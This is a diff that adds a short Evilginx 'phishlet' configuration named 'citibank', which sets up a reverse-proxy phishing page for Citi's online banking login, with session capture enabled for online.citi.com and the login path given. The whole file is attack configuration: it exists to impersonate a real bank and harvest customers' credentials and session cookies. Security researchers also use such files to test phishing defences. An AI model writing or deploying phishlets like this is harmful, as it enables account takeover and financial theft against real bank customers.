@@ -1,0 +1,9 @@
+name: 'citibank'
+author: '@evilginx'
+min_ver: '2.3.0'
+proxy_hosts:
+  - {phish_sub: 'online', orig_sub: 'online', domain: 'citi.com', session: true, is_landing: true}
+login:
+  domain: 'citi.com'
+  path: '/US/login.do'
+js_inject: []
